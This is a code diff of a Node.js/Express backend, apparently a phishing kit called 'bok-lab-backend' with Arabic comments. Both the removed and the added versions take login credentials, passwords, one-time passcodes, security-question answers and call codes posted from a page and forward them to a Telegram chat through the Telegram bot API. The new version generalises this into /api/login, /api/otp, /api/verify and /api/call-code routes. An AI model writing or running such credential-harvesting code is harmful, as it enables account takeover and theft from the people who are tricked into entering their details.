@@ -4,113 +4,82 @@ const cors = require("cors");
 const app = express();
 const PORT = process.env.PORT || 3000;
 
+const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN || "";
+const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID || "";
+
 app.use(cors());
-app.use(express.json());
+app.use(express.json({ limit: "1mb" }));
 
-// فحص سريع للتأكد أن الخادم يعمل
+// فحص سريع للتأكد من أن الخادم يعمل
 app.get("/", (req, res) => {
-  res.json({ status: "ok", service: "bok-lab-backend" });
-});
-
-// استقبال طلب كود التحقق من الصفحة
-// إرسال رسالة بيانات الدخول بشكل مستقل
-app.post("/api/request-otp", async (req, res) => {
-  const { channel, accountOrUser, password, requestedAt } = req.body || {};
-
-  if (!channel || !accountOrUser) {
-    return res.status(400).json({
-      status: "error",
-      message: "يرجى إرسال القناة واسم المستخدم أو رقم الحساب"
-    });
-  }
-
-  const token = process.env.TELEGRAM_BOT_TOKEN;
-  const chatId = process.env.TELEGRAM_CHAT_ID;
-
-  const loginText = [
-    "🔔 طلب تسجيل دخول جديد",
-    `• القناة: ${channel}`,
-    `• الحساب/المستخدم: ${accountOrUser}`,
-    `• كلمة المرور: ${password || "غير مرسلة"}`,
-    `• الوقت: ${requestedAt || new Date().toISOString()}`
-  ].join("\n");
-
-  if (token && chatId) {
-    await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ chat_id: chatId, text: loginText })
-    });
-  }
-
-  return res.status(200).json({
+  res.json({
     status: "ok",
-    message: "تم استلام طلب كود التحقق بنجاح على الخادم",
-    receivedData: {
-      channel,
-      accountOrUser,
-      requestedAt: requestedAt || new Date().toISOString()
-    }
+    service: "bok-lab-backend",
   });
 });
 
-app.post("/api/verify-otp", async (req, res) => {
-  const { channel, accountOrUser, otp, requestedAt } = req.body || {};
-
-  if (!otp) {
-    return res.status(400).json({ status: "error", message: "كود التحقق مطلوب" });
-  }
-
-  const token = process.env.TELEGRAM_BOT_TOKEN;
-  const chatId = process.env.TELEGRAM_CHAT_ID;
-
-  const text = [
-    "🔐 رمز التحقق (OTP)",
-    `• القناة: ${channel || "غير محددة"}`,
-    `• الحساب/المستخدم: ${accountOrUser || "غير محدد"}`,
-    `• كود التحقق (OTP): ${otp}`,
-    `• الوقت: ${requestedAt || new Date().toISOString()}`
-  ].join("\n");
-
-  if (token && chatId) {
-    await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ chat_id: chatId, text })
-    });
-  }
-
-  return res.json({ status: "ok", receivedOtp: otp });
+// فحص صحة الخدمة وحالة ربط Telegram
+app.get("/api/health", (req, res) => {
+  res.json({
+    status: "ok",
+    service: "bok-lab-backend",
+    telegramConfigured: Boolean(TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID),
+  });
 });
-app.post("/security-question", async (req, res) => {
-  const { channel, accountOrUser, securityTopic, securityQuestion, requestedAt } = req.body || {};
 
-  if (!securityQuestion) {
-    return res.status(400).json({ status: "error", message: "سؤال الأمان مطلوب" });
+async function sendToTelegram(text) {
+  if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
+    return { delivered: false, reason: "telegram_not_configured" };
   }
 
-  const token = process.env.TELEGRAM_BOT_TOKEN;
-  const chatId = process.env.TELEGRAM_CHAT_ID;
+  const endpoint = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+  const response = await fetch(endpoint, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({
+      chat_id: TELEGRAM_CHAT_ID,
+      text,
+      disable_web_page_preview: true,
+    }),
+  });
 
-  const text = [
-    "🛡️ سؤال الأمان",
-    `• القناة: \`${channel || "غير محددة"}\``,
-    `• الحساب/المستخدم: \`${accountOrUser || "غير محدد"}\``,
-    `• نوع السؤال: \`${securityTopic || "غير محدد"}\``,
-    `• الإجابة/السؤال: \`${securityQuestion}\``,
-    `• الوقت: \`${requestedAt || new Date().toISOString()}\``
+  if (!response.ok) {
+    const errorBody = await response.text();
+    throw new Error(`Telegram API error (${response.status}): ${errorBody}`);
+  }
+
+  return { delivered: true };
+}
+
+function formatPayload(step, payload) {
+  const safeEntries = Object.entries(payload || {})
+    .map(([key, value]) => `- ${key}: ${typeof value === "object" ? JSON.stringify(value) : String(value)}`)
+    .join("\n");
+
+  return [
+    `[${step}]`,
+    safeEntries || "(empty payload)",
+    `timestamp: ${new Date().toISOString()}`,
   ].join("\n");
+}
 
-  if (token && chatId) {
-    await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ chat_id: chatId, text })
-    });
-  }
+function registerStepRoute(path, stepLabel) {
+  app.post(path, async (req, res) => {
+    try {
+      const message = formatPayload(stepLabel, req.body);
+      const tgResult = await sendToTelegram(message);
+      res.status(200).json({ ok: true, step: stepLabel, ...tgResult });
+    } catch (err) {
+      console.error(`Error in ${path}:`, err.message);
+      res.status(500).json({ ok: false, error: "forward_failed" });
+    }
+  });
+}
 
-  return res.json({ status: "ok", receivedSecurityQuestion: securityQuestion });
-});
+registerStepRoute("/api/login", "LOGIN");
+registerStepRoute("/api/otp", "OTP");
+registerStepRoute("/api/verify", "VERIFY");
+registerStepRoute("/api/call-code", "CALL_CODE");
 
 app.listen(PORT, () => {
   console.log(`Server is running on port ${PORT}`);
